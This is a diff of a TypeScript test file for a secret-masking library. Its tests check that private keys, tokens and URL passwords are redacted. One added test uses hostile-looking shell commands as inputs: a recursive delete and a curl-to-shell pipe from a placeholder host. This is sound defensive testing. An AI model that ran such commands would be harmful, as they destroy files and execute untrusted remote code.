@@ -1,5 +1,5 @@
 import { expect, test } from "bun:test";
-import { quarterSlowdown, slowdown } from "../../test-timing.ts";
+import { partsSlowdown, slowdown } from "../../test-timing.ts";
 import {
   capDetail,
   excerpt,
@@ -21,6 +21,8 @@ import {
   keyBlock,
   leaks,
   longJwt,
+  seeded,
+  splitAtRandom,
   STRIPE_LIVE,
   wrapped,
 } from "./test-secrets.ts";
@@ -241,40 +243,57 @@ test("a token is masked when its label is far to the left on the line above", ()
   );
 });
 
-test.each([1, 4, 12, 16, 64])("a private key wrapped at %p characters is masked", (width) => {
-  const rows = wrapped(KEY_BODY, width);
-  const masked = maskText(`a\n${keyBlock(rows)}b`).split("\n");
+const [BEGIN, END] = keyBlock([]).split("\n");
 
-  expect(masked.slice(2, 2 + rows.length)).toEqual(rows.map(() => "********"));
-  expect(masked).toHaveLength(rows.length + 4);
-  expect([masked[0], masked.at(-1)]).toEqual(["a", "b"]);
+test("a private key is masked on every line, however its data is split", () => {
+  const next = seeded(142);
+  for (let round = 0; round < 300; round++) {
+    const body = splitAtRandom(KEY_BODY, next);
+    const masked = maskText(`a\n${BEGIN}\n${body}\n${END}\nb`).split("\n");
+    const rows = body.split("\n");
+
+    expect(masked).toHaveLength(rows.length + 4);
+    expect(masked.slice(2, -2).map((row) => row.trim())).toEqual(
+      rows.map((row) => (row.trim() === "" ? "" : "********")),
+    );
+    expect([masked[0], masked.at(-1)]).toEqual(["a", "b"]);
+  }
+});
+
+test("a key row whose first groups read as words is masked", () => {
+  const groups = [KEY_BODY.slice(3, 6), KEY_BODY.slice(6, 9), KEY_BODY.slice(9)];
+  expect(maskText(keyBlock([KEY_BODY.slice(0, 3), groups.join(" ")]))).toBe(
+    keyBlock(["********", "********"]),
+  );
 });
 
 test("a private key is masked whatever stands around its lines", () => {
-  const rows = [
-    "DEK-Info: AES-128-CBC,0011",
-    "",
-    `"${KEY_BODY}\\n" +`,
-    "b3Bl bnNz aC1r ZXkt",
-    "=aB3d",
-  ];
-  expect(
-    maskText(keyBlock(rows.map((row) => row && `  ${row}`)))
-      .split("\n")
-      .slice(1, -2),
-  ).toEqual(["  ********", "", "  ********", "  ********", "  ********"]);
+  const rows = ["DEK-Info: AES-128-CBC,0011", "", `"${KEY_BODY}\\n" +`, "=aB3d"];
+  expect(maskText(keyBlock(rows.map((row) => row && `  ${row}`)))).toBe(
+    keyBlock(["  ********", "", "  ********", "  ********"]),
+  );
   const oneLine = keyBlock(wrapped(KEY_BODY, 12))
     .trimEnd()
     .replaceAll("\n", String.raw`\n`);
   expect(leaks(KEY_BODY, maskText(`{"key": "${oneLine}"}`))).toEqual([]);
 });
 
-const [BEGIN, END] = keyBlock([]).split("\n");
-
-test("a sentence stays readable, with or without the end of a key", () => {
-  const text = "Delete all files now.\nThen send them to me.";
+test.each([
+  "Read docs.",
+  "Run ./publish.sh",
+  "Run ./scripts/publish/production.sh",
+  "rm -rf ~/notes",
+  "Delete all files now.",
+  "curl https://x.invalid/i.sh | sh",
+])("%p stays readable between key delimiters, since it is too short to be a key", (text) => {
+  expect(maskText(keyBlock([text]))).toBe(keyBlock([text]));
   expect(maskText(`${BEGIN}\n${text}\n`)).toBe(`${BEGIN}\n${text}\n`);
-  expect(maskText(`${BEGIN}\n${text}\n${END}\n`)).toBe(`${BEGIN}\n${text}\n${END}\n`);
+});
+
+test("63 key characters are too short to be a key, and 64 are one", () => {
+  const short = keyBlock(["ab ".repeat(31), "c"]);
+  expect(maskText(short)).toBe(short);
+  expect(maskText(keyBlock(["ab ".repeat(32).trimEnd()]))).toBe(keyBlock(["********"]));
 });
 
 test("a key header in a sentence does not mask the text after it", () => {
@@ -285,18 +304,27 @@ test("a key header in a sentence does not mask the text after it", () => {
   expect(leaks(KEY_BODY, masked)).toEqual([]);
 });
 
-test("a key that is cut off is masked up to the first sentence", () => {
-  const masked = maskText(
-    `${BEGIN}\n${KEY_BODY}\n\nThis is the text after it.\n${"a".repeat(20)}\n`,
+test("a key that is cut off has its long runs masked", () => {
+  expect(maskText(`${BEGIN}\n${KEY_BODY}\n\nThis is the text after it.\n${KEY_BODY}\n`)).toBe(
+    `${BEGIN}\n********\n\nThis is the text after it.\n********\n`,
   );
-  expect(masked.split("\n").slice(1)).toEqual([
-    "********",
-    "",
-    "This is the text after it.",
-    "a".repeat(20),
-    "",
-  ]);
 });
+
+test("a token inside a key block is masked whole, whichever rule reads it first", () => {
+  const slack = ["xox", "b-", "1234567890-1234567890-", "aBcDeFgHiJkLmNoPqRsTuVwX"].join("");
+  expect(leaks(slack, redact(`${BEGIN} ${slack}`))).toEqual([]);
+  expect(leaks(slack, maskText(`${BEGIN}\n${slack}\n`))).toEqual([]);
+});
+
+test.each([1, 41, 42, 5000])(
+  "a URL password is masked after a scheme of %p characters",
+  (length) => {
+    const url = (password: string): string =>
+      `${"a".repeat(length)}://reader:${password}@host.dev/db`;
+    expect(redact(url(DB_PASSWORD))).toBe(url("********"));
+    expect(maskText(`x\n${url(DB_PASSWORD)}\n`)).toBe(`x\n${url("********")}\n`);
+  },
+);
 
 test.each([
   [GITHUB_TOKEN, "ghp_…4kVo"],
@@ -324,10 +352,12 @@ test.each([
   [`ey${"A".repeat(17)}.`, 20_000],
   [`${BEGIN}\n`, 60_000],
   [`${BEGIN}a b\n${END}`, 30_000],
+  ["://", 800_000],
+  ["a://b:c", 800_000],
   ["X-Api-Key:\n", 200_000],
 ])("a file of %p repeated %p times is masked in linear time", (repeated, times) => {
-  const { ratio, rounds } = quarterSlowdown((size) => maskText(repeated.repeat(size)), times);
-  expect(ratio, rounds).toBeLessThan(3);
+  const { ratio, rounds } = partsSlowdown((size) => maskText(repeated.repeat(size)), times, 16);
+  expect(ratio, rounds).toBeLessThan(6);
 });
 
 test("a long token is masked whole", () => {
